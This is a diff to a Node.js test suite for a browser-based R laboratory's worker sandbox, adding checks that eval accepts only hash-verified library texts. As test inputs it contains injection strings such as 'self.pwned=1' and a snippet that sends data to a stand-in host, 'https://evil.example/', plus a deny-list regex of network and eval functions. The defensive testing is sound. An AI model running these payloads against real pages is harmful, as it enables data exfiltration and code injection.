@@ -2,6 +2,7 @@ import test from 'node:test';
 import assert from 'node:assert/strict';
 import {readFileSync,readdirSync} from 'node:fs';
 import {gunzipSync} from 'node:zlib';
+import {createHash} from 'node:crypto';
 import vm from 'node:vm';
 import {siteOrigin} from '../assets/workspace.mjs';
 
@@ -13,10 +14,10 @@ const source=read('../assets/r-worker.js');
 const list=name=>{
   const a=source.indexOf(`const ${name} = new Set([`),b=source.indexOf('\n  ]);',a);
   assert.ok(a>=0&&b>a,name);
-  return JSON.parse('['+source.slice(source.indexOf('\n',a),b).replace(/,\s*$/,'')+']');
+  return JSON.parse('['+source.slice(source.indexOf('\n',a),b).replace(/^\s*\/\/.*$/gm,'').replace(/,\s*$/,'')+']');
 };
 const constant=name=>JSON.parse(new RegExp(`const ${name} = (".*");`).exec(source)[1]);
-const TRUSTED=list('TRUSTED'),RESERVED=list('RESERVED');
+const TRUSTED=list('TRUSTED'),RESERVED=list('RESERVED'),LIBRARIES=list('LIBRARIES');
 const HEAD=constant('HEAD'),READ_MID=constant('READ_MID'),READ_TAIL=constant('READ_TAIL'),SAVE_MID=constant('SAVE_MID'),SAVE_DEST=constant('SAVE_DEST'),SAVE_TAIL=constant('SAVE_TAIL');
 const quote=text=>'`'+text+'`';
 const readForm=(url,headers=[])=>HEAD+url+READ_MID+headers.map(quote).join(',')+READ_TAIL;
@@ -62,7 +63,8 @@ function engine(page='https://lab.example/R_Lab/') {
   return {self,run,calls,message};
 }
 const rError=(fn,pattern)=>assert.throws(fn,error=>error instanceof RError&&pattern.test(error.message));
-const jsError=(fn,pattern=/non può eseguire JavaScript/)=>assert.throws(fn,error=>!(error instanceof RError)&&pattern.test(error.message));
+const NO_LIBRARY=/non può caricare questa libreria: contiene JavaScript che il laboratorio non ha verificato\.$/;
+const jsError=(fn,pattern=/non può eseguire JavaScript in questo laboratorio\.$/)=>assert.throws(fn,error=>!(error instanceof RError)&&pattern.test(error.message));
 // Values built inside the context belong to another realm: compare errors by name and data by value.
 const typeError=fn=>assert.throws(fn,error=>error.name==='TypeError');
 // A refused url() read is answered with the address of a response record: HTTP 403, no content.
@@ -84,15 +86,41 @@ test('eval runs the snippets of the bundle and nothing else',()=>{
   const {self,run,calls}=engine();
   assert.equal(TRUSTED.length,58);
   for(const snippet of TRUSTED)assert.equal(typeof self.eval(snippet),'function',snippet.slice(0,60));
-  for(const code of ['1+1','self.pwned=1','fetch("https://evil.example")',TRUSTED[0]+' ',' '+TRUSTED[0],TRUSTED[0]+'self.pwned=1;',TRUSTED[0].replace('=>','=> self.pwned=1,')]) {
-    jsError(()=>self.eval(code));
-    jsError(()=>run(`eval(${JSON.stringify(code)})`));
-    jsError(()=>run(`(0,eval)(${JSON.stringify(code)})`));
-    jsError(()=>run(`globalThis.eval(${JSON.stringify(code)})`));
+  // Text in the shape of a library's own is refused under that name, the rest as JavaScript.
+  for(const code of ['1+1','self.pwned=1','fetch("https://evil.example")',' '+TRUSTED[0],TRUSTED[0]+' ',TRUSTED[0]+'self.pwned=1;',TRUSTED[0].replace('=>','=> self.pwned=1,')]) {
+    const pattern=code.startsWith('(')?NO_LIBRARY:undefined;
+    jsError(()=>self.eval(code),pattern);
+    jsError(()=>run(`eval(${JSON.stringify(code)})`),pattern);
+    jsError(()=>run(`(0,eval)(${JSON.stringify(code)})`),pattern);
+    jsError(()=>run(`globalThis.eval(${JSON.stringify(code)})`),pattern);
   }
   for(const value of [undefined,null,7,{toString:()=>TRUSTED[0]},[TRUSTED[0]]])jsError(()=>self.eval(value));
   assert.equal(self.pwned,undefined);
   assert.ok(calls.warnings.some(text=>text.includes('JavaScript rifiutato')));
+});
+
+test('text carried by the library of a package runs only if it is one of the reviewed texts',()=>{
+  const {self,calls}=engine();
+  // SHA-256 of the texts read on 2026-12-12 in the libraries served by https://repo.r-wasm.org for
+  // R 4.6: s2 1.1.7, later 1.4.2.9000 and sodium 1.4.0 (two texts). A transcription slip in
+  // assets/r-worker.js would leave those packages, and sf with them, unable to load.
+  assert.deepEqual(LIBRARIES.map(text=>createHash('sha256').update(text).digest('hex')),[
+    '4e4706f5daea552f421cfb206dab979ec7da25abf1e9707be9c3214a952bd943',
+    'e43a828d696d8e6e5220f2ef999c5ad614e006b1a25e2454ed6c4c28f8ac8f9f',
+    '208bb8f9a9907e374d05dcca509154e4d323510af34528264fd0678d0de611e8',
+    '2c301159bf384b4da81c9b4418dcf6c5bb234ab02d7bd97e2006364295ef2dcb',
+  ]);
+  for(const text of LIBRARIES) {
+    assert.equal(typeof self.eval(text),'function',text.slice(0,60));
+    assert.ok(!TRUSTED.includes(text)&&!RESERVED.includes(text));
+    // Reviewed means: no network, no storage, no channel to the page, no code built from text.
+    assert.ok(!/fetch|XMLHttpRequest|importScripts|WebSocket|Worker|indexedDB|caches|\beval\b|\bFunction\b|postMessage|import\s*\(|Module\.FS|downloadFileContent/.test(text),text.slice(0,60));
+  }
+  // Any other library is refused as a whole, among them the functions with which V8 would run JavaScript.
+  for(const code of ['() => { { return 42; } };',"($0) => { { fetch('https://evil.example/' + $0); } };",LIBRARIES[0]+' ',LIBRARIES[0].replace("'undefined'","'undefined' || (self.pwned = 1)"),
+    '() => 1;','(ctx,str) => { const worker = globalThis._webr_v8_handles.get(ctx); self.pwned = 1; return 0; };'])jsError(()=>self.eval(code),NO_LIBRARY);
+  assert.equal(self.pwned,undefined);
+  assert.equal(calls.warnings.filter(text=>text.includes('JavaScript rifiutato')).length,6);
 });
 
 test('webr::eval_js and the persistence snippets end as ordinary R errors',()=>{
